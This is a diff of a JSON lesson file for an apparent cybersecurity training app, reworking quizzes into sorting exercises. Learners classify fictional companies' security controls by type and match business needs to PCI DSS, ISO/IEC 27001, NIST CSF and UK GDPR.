-   "text": "SECURITY MEASURES REGISTER: Hartley Logistics (fictional) warehouse and office, Dec 2026\n\nM1  Badge readers on every warehouse door; doors stay locked without a badge.\nM2  CCTV in the loading bay, with signs at the gate: 'CCTV in operation'.\nM3  Firewall rule blocking Remote Desktop (RDP) from the internet.\nM4  The IT lead reviews firewall and sign-in alerts every morning.\nM5  Acceptable use policy, signed by every new starter at induction.\nM6  Nightly backups, used last month to restore the stock system after a failed update.\nM7  The old till PCs can't run a supported Windows version, so they sit on their own VLAN with no internet access until they're replaced in March."
-  },
-  "steps": [
+  "intro": "Hartley Logistics has listed its security measures for an audit. Sort each one by what the control does.",
+  "why": "Auditors and exams both ask what kind of control something is. Knowing the type shows the gaps: a site with only locks and no logs can't tell what happened.",
+  "bins": [
    {
-    "type": "choice",
-    "q": "M1, badge readers on the doors: which category is it?",
-    "options": [
-     "Technical",
-     "Managerial",
-     "Operational",
-     "Physical"
-    ],
-    "answer": 3,
-    "explain": "It controls the physical way in. Category is about what the control is (technical, managerial, operational, physical); type is about what it does.",
-    "where": "M1",
-    "notes": [
-     "Badge readers use technology, but the category is about what the control guards: the way in to the building.",
-     "Managerial controls are policies and plans. This one is on the door.",
-     "Operational controls are routines people carry out. This is a fitted barrier.",
-     null
-    ]
+    "id": "preventive",
+    "label": "Preventive",
+    "meaning": "Stops it happening",
+    "icon": "lock"
    },
    {
-    "type": "choice",
-    "q": "M1 again: what type of control is it?",
-    "options": [
-     "Preventive: stops it happening",
-     "Detective: spots it when it happens",
-     "Corrective: puts things right afterwards",
-     "Deterrent: puts people off trying"
-    ],
-    "answer": 0,
-    "explain": "Locked doors stop people getting in.",
-    "where": "M1",
-    "notes": [
-     null,
-     "A badge reader can log entries, but its main job is to keep the door shut to people without a badge.",
-     "It doesn't repair anything after an incident. What does a locked door do?",
-     "It's more than off-putting; it physically stops entry."
-    ]
+    "id": "detective",
+    "label": "Detective",
+    "meaning": "Spots it when it happens",
+    "icon": "eye"
    },
    {
-    "type": "choice",
-    "q": "M2: the signs at the gate saying 'CCTV in operation' are mainly...",
-    "options": [
-     "Preventive: stops it happening",
-     "Detective: spots it when it happens",
-     "Corrective: puts things right afterwards",
-     "Deterrent: puts people off trying"
-    ],
-    "answer": 3,
-    "explain": "The cameras themselves are detective (they record what happens); the signs exist to put people off. One measure can do more than one job.",
-    "where": "CCTV in operation",
-    "notes": [
-     "Signs don't stop anyone physically. What are they for?",
-     "The cameras detect. The signs do a different job.",
-     "Signs don't put anything right afterwards.",
-     null
-    ]
+    "id": "corrective",
+    "label": "Corrective",
+    "meaning": "Puts things right afterwards",
+    "icon": "refresh"
    },
    {
-    "type": "choice",
-    "q": "M4: the IT lead reviewing alerts every morning is...",
-    "options": [
-     "Technical and preventive",
-     "Operational and detective",
-     "Physical and corrective",
-     "Managerial and deterrent"
-    ],
-    "answer": 1,
-    "explain": "It's carried out by people as a routine (operational), and it finds things that have happened (detective).",
-    "where": "M4",
-    "notes": [
-     "A person reading alerts isn't a technical control, and reading alerts doesn't stop anything happening.",
-     null,
-     "It isn't a barrier, and it doesn't fix things. It's a routine that finds problems.",
-     "Managerial controls are policies. This is daily work done by a person."
-    ]
+    "id": "deterrent",
+    "label": "Deterrent",
+    "meaning": "Puts people off trying",
+    "icon": "alert"
    },
    {
-    "type": "choice",
-    "q": "M5: the acceptable use policy is best described as...",
-    "options": [
-     "Technical, preventive",
-     "Managerial, directive (it tells people what they must and mustn't do)",
-     "Physical, deterrent",
-     "Operational, corrective"
-    ],
-    "answer": 1,
-    "explain": "Policies are managerial controls. A directive control sets the rules; it relies on people following them.",
-    "where": "M5",
-    "notes": [
-     "A policy is written rules, not software, and it can't stop anything by itself.",
-     null,
-     "A policy isn't a physical thing, and deterring isn't quite its job: it sets the rules.",
-     "It isn't a routine that fixes problems. It tells people what to do."
-    ]
+    "id": "directive",
+    "label": "Directive",
+    "meaning": "Tells people the rule",
+    "icon": "list"
    },
    {
-    "type": "choice",
-    "q": "M6: restoring the stock system from last night's backup was...",
-    "options": [
-     "Preventive: stops it happening",
-     "Detective: spots it when it happens",
-     "Corrective: puts things right afterwards",
-     "Deterrent: puts people off trying"
-    ],
-    "answer": 2,
-    "explain": "It put things right after something went wrong.",
-    "where": "M6",
-    "notes": [
-     "The restore came after something went wrong. Prevention would come before.",
-     "Restoring doesn't spot anything. It puts things right.",
-     null,
-     "A backup restore doesn't put anyone off. It fixes the damage."
-    ]
-   },
-   {
-    "type": "choice",
-    "q": "M7: the isolated till PCs are an example of...",
-    "options": [
-     "A preventive control that replaces patching",
-     "A compensating control: an alternative that reduces the risk while the proper fix (supported software) isn't possible",
-     "A deterrent control",
-     "Accepting the risk with no action"
-    ],
-    "answer": 1,
-    "explain": "Compensating controls cover a gap for a time. The register is right to give an end date: they're not a permanent answer.",
-    "where": "M7",
-    "notes": [
-     "Isolation reduces the risk but doesn't replace patching; the register gives it an end date.",
-     null,
-     "It isn't there to put people off. It covers for a missing fix.",
-     "Isolating the tills is an action taken because of the risk, so it isn't just accepting it."
-    ]
+    "id": "compensating",
+    "label": "Compensating",
+    "meaning": "Stands in while the proper fix isn't possible",
+    "icon": "key"
    }
   ],
+  "cards": [
+   {
+    "id": "M1",
+    "meta": "Warehouse doors",
+    "text": "Badge readers on every warehouse door. The doors stay locked without a badge.",
+    "short": "Badge readers on the doors",
+    "bins": [
+     "preventive"
+    ],
+    "why": "A locked door stops people getting in, so this is preventive. Because it guards the building it is also a physical control. Category is what a control is made of. Type is what it does.",
+    "hint": "Does the door stop someone, or only record them afterwards?",
+    "notes": {
+     "detective": "A badge reader can log who came in, but its main job is to keep the door shut.",
+     "corrective": "It doesn't repair anything after an incident. What does a locked door do?",
+     "deterrent": "It's more than off-putting. It physically stops entry.",
+     "directive": "It isn't a written rule. It's a fitted barrier.",
+     "compensating": "This is the proper control for the door, not a stand-in for a missing one."
+    }
+   },
+   {
+    "id": "M2",
+    "meta": "Loading bay",
+    "text": "Signs at the gate say CCTV is in operation. Cameras cover the loading bay.",
+    "short": "CCTV signs at the gate",
+    "bins": [
+     "deterrent"
+    ],
+    "why": "The cameras record what happens, which is detective. The signs exist to put people off. One measure can do more than one job. Sort the signs by their own job: deterrent.",
+    "hint": "The cameras record. What are the signs for?",
+    "notes": {
+     "preventive": "Signs don't stop anyone physically. What are they for?",
+     "detective": "The cameras detect. The signs do a different job.",
+     "corrective": "Signs don't put anything right afterwards.",
+     "directive": "They don't set the rules for staff. They warn people they are being watched.",
+     "compensating": "Nothing is missing here. The signs have their own job."
+    }
+   },
+   {
+    "id": "M3",
+    "meta": "Firewall",
+    "text": "A firewall rule blocks Remote Desktop from the internet.",
+    "short": "RDP blocked from the internet",
+    "bins": [
+     "preventive"
+    ],
+    "why": "The rule refuses the connection before anyone can log in. It is preventive, and technical: the firewall enforces it, not a person or a lock.",
+    "hint": "Does the rule stop the connection, or only notice it?",
+    "notes": {
+     "detective": "A block stops the connection. It doesn't just record it.",
+     "corrective": "Nothing has gone wrong yet. The rule is there beforehand.",
+     "deterrent": "An attacker may never see it. The firewall refuses the connection.",
+     "directive": "A firewall rule enforces itself. A policy only tells people what to do.",
+     "compensating": "This is the right control for an exposed service, not a temporary stand-in."
+    }
+   },
+   {
+    "id": "M4",
+    "meta": "Each morning",
+    "text": "The IT lead reviews firewall and sign-in alerts every morning.",
+    "short": "Morning review of alerts",
+    "bins": [
+     "detective"
+    ],
+    "why": "A person reads what has already happened, as a daily routine. That is detective. Because people carry it out, it is operational rather than technical.",
+    "hint": "The alerts already exist. What does reading them each morning do?",
+    "notes": {
+     "preventive": "Reading yesterday's alerts doesn't stop what already happened.",
+     "corrective": "Reviewing doesn't put the system back. It finds problems.",
+     "deterrent": "A morning review doesn't put an attacker off.",
+     "directive": "It isn't a policy. It's daily work done by a person.",
+     "compensating": "The alerting tool is already there. The review is how someone notices."
+    }
+   },
+   {
+    "id": "M5",
+    "meta": "Induction",
+    "text": "An acceptable use policy, signed by every new starter at induction.",
+    "short": "Acceptable use policy",
+    "bins": [
+     "directive"
+    ],
+    "why": "A policy sets the rules and relies on people following them. Policies are managerial controls. A directive control tells people what they must and mustn't do.",
+    "hint": "Can a signed policy stop anything by itself?",
+    "notes": {
+     "preventive": "A policy can't stop an action on its own. It tells people the rule.",
+     "detective": "Signing a policy doesn't spot misuse.",
+     "corrective": "It doesn't fix a breach after the fact.",
+     "deterrent": "Putting people off isn't quite its job. It sets what is allowed.",
+     "compensating": "It isn't standing in for a missing tool. It is the rule itself."
+    }
+   },
+   {
+    "id": "M6",
+    "meta": "Last month",
+    "text": "Nightly backups were used to restore the stock system after a failed update.",
+    "short": "Stock system restored from backup",
+    "bins": [
+     "corrective"
+    ],
+    "why": "The restore put the stock system right after the update failed. Keeping the backup is what makes that possible. The act of restoring is corrective.",
+    "hint": "Did the backup stop the failed update, or put things right after it?",
+    "notes": {
+     "preventive": "The restore came after something went wrong. Prevention would come before.",
+     "detective": "Restoring doesn't spot anything. It puts things right.",
+     "deterrent": "A backup restore doesn't put anyone off.",
+     "directive": "It isn't a rule for staff. It fixes the damage.",
+     "compensating": "The restore is the proper fix here, not a stand-in for something else."
+    }
+   },
+   {
+    "id": "M7",
+    "meta": "Until March",
+    "text": "The old till PCs can't run a supported Windows version, so they sit on their own network with no internet until they are replaced in March.",
+    "short": "Old tills isolated until March",
+    "bins": [
+     "compensating"
+    ],
+    "why": "A compensating control covers a gap for a time. Isolation reduces the risk while the tills can't be patched. It is not a permanent answer, which is why the register gives an end date.",
+    "hint": "Can they patch the tills today? What are they doing instead, and for how long?",
+    "notes": {
+     "preventive": "Isolation reduces the risk, but it doesn't replace patching. The proper fix is still coming.",
+     "detective": "The separate network doesn't spot attacks. It limits where the tills can reach.",
+     "corrective": "Nothing has been put back. The weakness is still there until March.",
+     "deterrent": "It isn't there to put people off. It covers for a missing fix.",
+     "directive": "It isn't a policy. It's a temporary technical limit."
+    }
+   }
+  ],
+  "after": {
+   "q": "The badge readers are preventive. Which category are they?",
+   "options": [
+    "Technical",
+    "Managerial",
+    "Operational",
+    "Physical"
+   ],
+   "answer": 3,
+   "explain": "Category is what the control is. A badge reader guards the way into the building, so it is physical. Type is what it does, which you already sorted as preventive.",
+   "notes": [
+    "Badge readers use technology, but the category follows what they guard: the door.",
+    "Managerial controls are policies and plans. This one is on the door.",
+    "Operational controls are routines people carry out. This is a fitted barrier.",
+    null
+   ],
+   "hint": "Is it a policy, a person's routine, or something fitted to the door?"
+  },
   "next": [
    {
     "label": "NIST: Security and privacy controls (SP 800-53)",
     "url": "https://csrc.nist.gov/pubs/sp/800/53/r5/upd1/final"
    }
   ],
-  "why": "Auditors and exams both ask what kind of control something is. Knowing the type shows the gaps: a site with only locks and no logs can't tell what happened."
+  "simplification": "A real control often does two jobs. The cameras record (detective) while the sign puts people off (deterrent). Here each measure is sorted by its main job. The category (technical, managerial, operational or physical) is named in the reason, and asked once at the end."
  },
  {
   "id": "map-the-attack",
@@ -10022,6 +10539,7 @@
   "category": "Governance",
   "track": "SOC",
   "minutes": 8,
+  "level": "Intermediate",
   "lesson": "frameworks",
   "title": "Map it to the frameworks",
   "skill": "Map an incident's steps to MITRE ATT&CK tactics and a business's plans to the NIST Cybersecurity Framework functions",
@@ -10192,6 +10710,7 @@
   "category": "Vulnerabilities",
   "track": "Vulnerability management",
   "minutes": 8,
+  "level": "Intermediate",
   "lesson": "zero-day",
   "title": "No patch yet",
   "skill": "Read an advisory for an exploited zero-day and choose what to do before, and after, a patch exists",
@@ -10319,6 +10838,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "data-breach",
   "title": "The 72-hour clock",
   "skill": "Decide which personal data breaches to report to the ICO, when, and who else needs telling",
@@ -10459,6 +10979,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "nation-state",
   "title": "Hunting a quiet visitor",
   "skill": "Turn a government threat advisory into a hunt in your own logs, and recognise living off the land",
@@ -10590,6 +11111,7 @@
   "category": "Web & cloud",
   "track": "Web security",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "ai-security",
   "title": "The email that gave orders",
   "skill": "Recognise indirect prompt injection, follow how data left, and choose controls for an AI assistant",
@@ -10719,6 +11241,7 @@
   "category": "Vulnerabilities",
   "track": "Networking",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "iot-ot",
   "title": "What's on the factory network?",
   "skill": "Read a scan of an industrial network: recognise PLCs and HMIs, spot the risky services, and choose controls when patching isn't an option",
@@ -10849,6 +11372,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 6,
+  "level": "Beginner",
   "lesson": "cia-triad",
   "title": "Which pillar broke?",
   "skill": "Decide whether an incident hit confidentiality, integrity or availability, and why that framing drives the response",
@@ -10973,137 +11497,135 @@
  },
  {
   "id": "frameworks-which-fits",
-  "kind": "doc",
+  "kind": "sort",
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "frameworks",
+  "stage": "diagnose",
   "title": "Which framework, which function?",
-  "skill": "Match a real need to the right framework, and place response actions in the NIST CSF functions",
+  "skill": "Match a real need to the right framework, and place one response action in the NIST CSF functions",
   "card": "Pick the right rulebook",
-  "intro": "Oakhart Retail (fictional) is tidying up its security governance. Read what each team needs and decide which framework or function fits.",
-  "artifact": {
-   "kind": "doc",
-   "name": "Governance notes",
-   "text": "Planning notes, Oakhart Retail (fictional).\n\nNEED 1: We take card payments online and must follow a mandatory industry standard, or the card schemes can fine us and withdraw card processing.\n\nNEED 2: We want a certifiable information security management system (ISMS) we can be audited against and show customers a certificate for.\n\nNEED 3: The board wants a plain, voluntary way to describe our whole security programme in five or six functions, from governance through to recovery, so they can see gaps at a glance.\n\nNEED 4: We hold personal data on UK customers and must meet a legal duty, including reporting certain breaches to the ICO within 72 hours.\n\nDuring a recent incident the team: (a) restored the shop from backups, (b) blocked the attacker's IP at the firewall while it was live, (c) wrote up lessons learned and told the ICO.\nThe NIST CSF 2.0 functions are: Govern, Identify, Protect, Detect, Respond, Recover.",
-   "placeholder": "e.g. 72 hours"
-  },
-  "steps": [
+  "intro": "Oakhart Retail is tidying up its security governance. Sort each need to the framework that fits it.",
+  "why": "Frameworks are how a business proves it's secure to customers, insurers and regulators. Picking the right one saves months of work.",
+  "bins": [
    {
-    "type": "choice",
-    "q": "NEED 1 (mandatory standard for taking card payments). Which one is it?",
-    "options": [
-     "ISO/IEC 27001",
-     "PCI DSS",
-     "NIST CSF",
-     "UK GDPR"
-    ],
-    "answer": 1,
-    "explain": "PCI DSS is the card industry's mandatory standard for anyone storing, processing or transmitting cardholder data. It is contractual, not law.",
-    "where": "card payments",
-    "notes": [
-     "That's a certifiable management system, chosen by choice. Card payments bring a mandatory standard of their own.",
-     null,
-     "NIST CSF is a voluntary framework. The card schemes require something specific.",
-     "UK GDPR covers personal data in general. The card industry has its own standard."
-    ]
+    "id": "pci",
+    "label": "PCI DSS",
+    "meaning": "Mandatory standard for taking card payments",
+    "icon": "lock"
    },
    {
-    "type": "choice",
-    "q": "NEED 2 (a certifiable ISMS you can show a certificate for). Which one?",
-    "options": [
-     "ISO/IEC 27001",
-     "PCI DSS",
-     "NIST CSF",
-     "Cyber Essentials only"
-    ],
-    "answer": 0,
-    "explain": "ISO/IEC 27001 defines an information security management system you can be independently certified against.",
-    "where": "certifiable information security management system",
-    "notes": [
-     null,
-     "That's for card payments only, and it's a contractual standard rather than a management system.",
-     "NIST CSF is a framework to organise security, but you can't be certified against it.",
-     "Cyber Essentials certifies a few technical controls, not a whole management system."
-    ]
+    "id": "iso",
+    "label": "ISO/IEC 27001",
+    "meaning": "A management system you can be certified against",
+    "icon": "list"
    },
    {
-    "type": "choice",
-    "q": "NEED 4 (legal duty, breaches reported to the ICO within 72 hours). Which one?",
-    "options": [
-     "ISO/IEC 27001",
-     "PCI DSS",
-     "NIST CSF",
-     "UK GDPR"
-    ],
-    "answer": 3,
-    "explain": "UK GDPR (with the Data Protection Act 2018) is the law covering personal data, and it sets the 72-hour reporting duty to the ICO.",
-    "where": "72 hours",
-    "notes": [
-     "That's a voluntary standard. A legal duty with a 72-hour clock comes from the law.",
-     "PCI DSS is contractual and about card data. This need is a legal duty about personal data.",
-     "NIST CSF is a voluntary US framework. A UK legal duty comes from UK law.",
-     null
-    ]
+    "id": "nist",
+    "label": "NIST CSF",
+    "meaning": "A voluntary picture of the whole programme",
+    "icon": "cycle"
    },
    {
-    "type": "choice",
-    "q": "In the incident, blocking the live attacker's IP at the firewall belongs to which NIST CSF function?",
-    "options": [
-     "Identify",
-     "Protect",
-     "Respond",
-     "Recover"
-    ],
-    "answer": 2,
-    "explain": "Acting to contain an incident that is under way is Respond. Restoring the shop from backups afterwards is Recover.",
-    "where": "blocked the attacker's IP",
-    "notes": [
-     "Identify is knowing your assets and risks before an incident. This is during one.",
-     "Protect is safeguards set up in advance. Blocking a live attacker is acting on an incident.",
-     null,
-     "Recover is restoring afterwards. The attacker is still active."
-    ]
+    "id": "gdpr",
+    "label": "UK GDPR",
+    "meaning": "The law for personal data",
+    "icon": "shield"
    }
   ],
+  "cards": [
+   {
+    "id": "NEED-1",
+    "meta": "Card payments",
+    "text": "Oakhart takes card payments online. If they don't follow the card schemes' standard, the schemes can fine them and stop them taking cards.",
+    "short": "Card schemes can fine them",
+    "bins": [
+     "pci"
+    ],
+    "why": "PCI DSS is the card industry's mandatory standard for anyone storing, processing or transmitting card data. It comes from the card schemes' contract, not from the law.",
+    "hint": "Who can fine them and stop the card payments?",
+    "notes": {
+     "iso": "That's a management system you choose, and can be certified for. Card payments bring a mandatory standard of their own.",
+     "nist": "NIST CSF is voluntary. The card schemes require something specific.",
+     "gdpr": "UK GDPR covers personal data in general. The card industry has its own standard."
+    }
+   },
+   {
+    "id": "NEED-2",
+    "meta": "A certificate",
+    "text": "They want an information security management system an auditor can certify, and a certificate to show customers.",
+    "short": "A certificate for the whole system",
+    "bins": [
+     "iso"
+    ],
+    "why": "ISO/IEC 27001 defines an information security management system you can be independently certified against.",
+    "hint": "Which of these can an auditor certify, for security as a whole rather than for card data?",
+    "notes": {
+     "pci": "That's for card payments, and it is a contractual standard rather than a management system for the whole business.",
+     "nist": "NIST CSF organises a security programme, but you can't be certified against it.",
+     "gdpr": "UK GDPR is a legal duty. It doesn't hand you a certificate for a management system."
+    }
+   },
+   {
+    "id": "NEED-3",
+    "meta": "The board",
+    "text": "The board wants a plain, voluntary way to describe the whole programme in a handful of functions, from how they govern it through to how they recover.",
+    "short": "A voluntary overview for the board",
+    "bins": [
+     "nist"
+    ],
+    "why": "NIST CSF 2.0 is voluntary. Its functions (Govern, Identify, Protect, Detect, Respond, Recover) are a way to see gaps. You can't be certified against it, and it isn't a law.",
+    "hint": "They want a voluntary overview, not a certificate and not a law.",
+    "notes": {
+     "pci": "PCI DSS is mandatory, and only about card data. The board asked for the whole programme.",
+     "iso": "ISO/IEC 27001 can be certified. The board asked for something voluntary they can look across.",
+     "gdpr": "UK GDPR is a legal duty about personal data, not a way to describe the whole programme."
+    }
+   },
+   {
+    "id": "NEED-4",
+    "meta": "UK customers",
+    "text": "They hold personal data on UK customers, and must report certain breaches to the ICO within 72 hours.",
+    "short": "72 hours to tell the ICO",
+    "bins": [
+     "gdpr"
+    ],
+    "why": "UK GDPR, with the Data Protection Act 2018, is the law covering personal data. It sets the 72-hour duty to tell the ICO.",
+    "hint": "A legal duty, and a 72-hour clock. Which one of these is law?",
+    "notes": {
+     "pci": "PCI DSS is a contract about card data. This need is a legal duty about personal data.",
+     "iso": "That's a voluntary standard. A 72-hour reporting clock comes from the law.",
+     "nist": "NIST CSF is a voluntary US framework. A UK legal duty comes from UK law."
+    }
+   }
+  ],
+  "after": {
+   "q": "During an incident the team blocked the attacker's address at the firewall while it was still going on. Which NIST CSF function is that?",
+   "options": [
+    "Identify",
+    "Protect",
+    "Respond",
+    "Recover"
+   ],
+   "answer": 2,
+   "explain": "Acting to contain an incident that is under way is Respond. Restoring the shop from backups afterwards is Recover.",
+   "notes": [
+    "Identify is knowing your assets and risks before an incident. This is during one.",
+    "Protect is safeguards set up in advance. Blocking a live attacker is acting on an incident.",
+    null,
+    "Recover is restoring afterwards. The attacker is still active."
+   ],
+   "hint": "Is the attacker still active, or are they getting back to normal?"
+  },
   "next": [
    {
     "label": "NIST Cybersecurity Framework 2.0",
     "url": "https://www.nist.gov/cyberframework"
    }
   ],
-  "stage": "diagnose",
-  "visual": {
-   "why": "Each scenario below suits one of these four rulebooks. Skim what each is for before you match them up.",
-   "kind": "concept",
-   "concept": {
-    "type": "cards",
-    "title": "Four rulebooks, four jobs",
-    "items": [
-     {
-      "label": "PCI DSS",
-      "text": "Mandatory card-payment security standard",
-      "icon": "lock"
-     },
-     {
-      "label": "ISO 27001",
-      "text": "Certifiable information security management system",
-      "icon": "doc"
-     },
-     {
-      "label": "NIST CSF",
-      "text": "Voluntary framework in six functions",
-      "icon": "cycle"
-     },
-     {
-      "label": "UK GDPR",
-      "text": "Law for personal data; 72-hour breach reports",
-      "icon": "shield"
-     }
-    ]
-   }
-  },
-  "why": "Frameworks are how a business proves it's secure to customers, insurers and regulators. Picking the right one saves months of work."
+  "simplification": "A real programme uses several of these at once. Here each need maps to one, so the difference between a law, a contract, a certificate and a voluntary framework stays clear."
  },
  {
   "id": "risk-gone-wrong",
@@ -11111,6 +11633,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "risk",
   "stage": "diagnose",
   "title": "Why did the register miss it?",
@@ -11224,6 +11747,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "law",
   "stage": "diagnose",
   "title": "Which rule was broken?",
@@ -11343,6 +11867,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 10,
+  "level": "Intermediate",
   "title": "The attack path: where would you catch it?",
   "card": "Pick two detections and replay an intrusion",
   "skill": "Place detections along an attack path and explain defence in depth",
@@ -11397,6 +11922,7 @@
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "attack-models",
   "stage": "diagnose",
   "title": "Which model answers the question?",
@@ -11534,142 +12060,145 @@
  },
  {
   "id": "controls-what-was-missing",
-  "kind": "doc",
+  "kind": "sort",
   "category": "Governance",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "security-controls",
+  "stage": "diagnose",
   "title": "Which control was missing?",
-  "skill": "Read an incident and name the control type that would have prevented, detected or corrected it",
+  "skill": "Read an incident and name the control type that would have prevented, detected or stood in for the gap",
   "card": "The control that wasn't there",
-  "intro": "Each short case below went wrong because a control was missing. Decide which type of control would have made the difference.",
-  "artifact": {
-   "kind": "doc",
-   "name": "After-action notes",
-   "text": "Control categories: technical, managerial, operational, physical.\nControl types: preventive (stops it), deterrent (discourages it), detective (spots it), corrective (fixes it after), compensating (a stand-in), directive (tells people what to do).\n\nCASE 1\nAn ex-employee's login still worked three weeks after they left and was used to download files. There was no joiners/movers/leavers process to disable accounts on the day someone leaves.\n\nCASE 2\nMalware ran for eleven days before anyone noticed, because no one was reading the endpoint alerts. The tool was installed, but nothing turned its warnings into action.\n\nCASE 3\nA visitor walked into the server room and unplugged a switch. The door had a sign saying 'Authorised staff only' but no lock.\n\nCASE 4\nA legacy app cannot support multi-factor authentication. The team cannot fix the app, so they put it behind a VPN that does require MFA, and restrict it to the office network.",
-   "placeholder": "e.g. no joiners/movers/leavers process"
-  },
-  "steps": [
+  "intro": "Each short case went wrong because a control was missing. Sort it by the type that would have made the difference.",
+  "why": "Most real incidents aren't clever attacks: a control was simply missing. Spotting which one is what turns a review into a fix.",
+  "bins": [
    {
-    "type": "choice",
-    "q": "CASE 1 (a leaver's account still worked). The missing control is best described as:",
-    "options": [
-     "A detective technical control",
-     "A preventive operational control: a leavers process that disables accounts promptly",
-     "A physical control",
-     "A compensating control"
-    ],
-    "answer": 1,
-    "explain": "A joiners/movers/leavers process is an operational, preventive control. Disabling the account on the leaving day would have stopped the download outright.",
-    "where": "joiners/movers/leavers",
-    "notes": [
-     "Spotting the download after it happened is too late. The account shouldn't have worked at all.",
-     null,
-     "Locks don't stop an account. The gap was a process.",
-     "A compensating control stands in for an ideal one. Here the ideal one was simple to have."
-    ]
+    "id": "preventive",
+    "label": "Preventive",
+    "meaning": "Would have stopped it",
+    "icon": "lock"
    },
    {
-    "type": "choice",
-    "q": "CASE 2 (malware ran eleven days unseen). What was missing?",
-    "options": [
-     "A preventive control: better antivirus",
-     "A detective control that someone actually monitors, so alerts become action",
-     "A physical control",
-     "A deterrent control"
-    ],
-    "answer": 1,
-    "explain": "The preventive tool existed. What was missing was a working detective control: alerts no one reads cannot catch anything. Monitoring turns the signal into a response.",
-    "where": "no one was reading the endpoint alerts",
-    "notes": [
-     "The antivirus did alert. Better antivirus wouldn't help if nobody reads it.",
-     null,
-     "The malware wasn't stopped by a door. The gap was people watching alerts.",
-     "Putting people off doesn't help with malware already running."
-    ]
+    "id": "detective",
+    "label": "Detective",
+    "meaning": "Would have spotted it",
+    "icon": "eye"
    },
    {
-    "type": "choice",
-    "q": "CASE 3 (a visitor unplugged a switch). The sign was a deterrent. What was actually needed?",
-    "options": [
-     "A preventive physical control: a lock on the server room door",
-     "A directive control: a longer sign",
-     "A corrective control",
-     "A detective managerial control"
-    ],
-    "answer": 0,
-    "explain": "A sign only deters. A lock is a preventive physical control that stops an unauthorised person getting in at all.",
-    "where": "no lock",
-    "notes": [
-     null,
-     "A longer sign is still only a sign.",
-     "Fixing it afterwards is what happened. Something should have stopped the visitor.",
-     "Noticing later doesn't keep the visitor out."
-    ]
+    "id": "corrective",
+    "label": "Corrective",
+    "meaning": "Would have put it right afterwards",
+    "icon": "refresh"
    },
    {
-    "type": "choice",
-    "q": "CASE 4 (legacy app can't do MFA, so it is put behind a VPN that does). That VPN is a:",
-    "options": [
-     "Preventive control that fixes the app",
-     "Detective control",
-     "Compensating control",
-     "Deterrent control"
-    ],
-    "answer": 2,
-    "explain": "A compensating control is a stand-in used when the ideal control cannot be applied. The app still cannot do MFA, so the VPN provides the protection in its place.",
-    "where": "behind a VPN",
-    "notes": [
-     "The app still can't do MFA. The VPN stands in for it.",
-     "The VPN blocks access without MFA; it doesn't just spot problems.",
-     null,
-     "It does more than put people off: it requires MFA."
-    ]
+    "id": "deterrent",
+    "label": "Deterrent",
+    "meaning": "Would have put people off",
+    "icon": "alert"
+   },
+   {
+    "id": "compensating",
+    "label": "Compensating",
+    "meaning": "A stand-in, because the ideal control can't be used",
+    "icon": "key"
    }
   ],
+  "cards": [
+   {
+    "id": "CASE-1",
+    "meta": "Three weeks later",
+    "text": "An ex-employee's login still worked three weeks after they left, and was used to download files. Nobody disables accounts on the day someone leaves.",
+    "short": "Leaver's account still worked",
+    "bins": [
+     "preventive"
+    ],
+    "why": "A leavers process is operational and preventive. Disabling the account on the leaving day would have stopped the download outright.",
+    "hint": "Should that login have worked at all?",
+    "notes": {
+     "detective": "Spotting the download afterwards is too late. The account shouldn't have worked.",
+     "corrective": "Putting the files back doesn't stop the next leaver. The account should have been closed.",
+     "deterrent": "A warning doesn't disable an account.",
+     "compensating": "The ideal control was simple to have. This isn't a stand-in for something impossible."
+    }
+   },
+   {
+    "id": "CASE-2",
+    "meta": "Eleven days",
+    "text": "Malware ran for eleven days before anyone noticed, because nobody was reading the endpoint alerts. The tool was installed.",
+    "short": "Alerts nobody read",
+    "bins": [
+     "detective"
+    ],
+    "why": "The preventive tool existed and did alert. What was missing was a detective control that someone actually watches. Alerts nobody reads cannot catch anything.",
+    "hint": "The tool was already there. What did nobody do?",
+    "notes": {
+     "preventive": "Better antivirus wouldn't help if nobody reads the alerts it already raises.",
+     "corrective": "Cleaning up after eleven days is what you do later. The gap was noticing it.",
+     "deterrent": "Putting people off doesn't help with malware already running.",
+     "compensating": "Nothing was standing in. The alerts existed and were ignored."
+    }
+   },
+   {
+    "id": "CASE-3",
+    "meta": "Server room",
+    "text": "A visitor walked into the server room and unplugged a switch. The door had a sign saying authorised staff only, and no lock.",
+    "short": "Visitor unplugged a switch",
+    "bins": [
+     "preventive"
+    ],
+    "why": "The sign only deters, and the visitor ignored it. A lock is a preventive physical control. It stops an unauthorised person getting in at all.",
+    "hint": "The sign was already there. What was the door missing?",
+    "notes": {
+     "detective": "A camera might show who did it afterwards. It would not have kept them out.",
+     "corrective": "Plugging the switch back in is afterwards. Something should have stopped the visitor.",
+     "deterrent": "The sign was the deterrent, and the visitor walked in anyway.",
+     "compensating": "A lock is the ordinary control for a server room, not a stand-in."
+    }
+   },
+   {
+    "id": "CASE-4",
+    "meta": "Legacy app",
+    "text": "A legacy app cannot do multi-factor authentication. The team cannot change the app, so they put it behind a VPN that does require it, and only on the office network.",
+    "short": "App behind a VPN that asks for MFA",
+    "bins": [
+     "compensating"
+    ],
+    "why": "A compensating control stands in when the ideal one cannot be applied. The app still cannot do multi-factor authentication. The VPN provides that check instead.",
+    "hint": "Can they turn the check on inside the app itself?",
+    "notes": {
+     "preventive": "The VPN does stop access without the extra check, but it doesn't fix the app. It stands in for the control the app can't do.",
+     "detective": "The VPN decides who gets in. It doesn't only spot a problem afterwards.",
+     "corrective": "Nothing is being repaired after an incident.",
+     "deterrent": "It does more than put people off. It requires the extra check."
+    }
+   }
+  ],
+  "after": {
+   "q": "The server room already had a sign. Why wasn't that enough?",
+   "options": [
+    "Deterrents always fail",
+    "A deterrent only puts people off. It doesn't stop someone who ignores the sign",
+    "A sign is a corrective control",
+    "The sign should have been longer"
+   ],
+   "answer": 1,
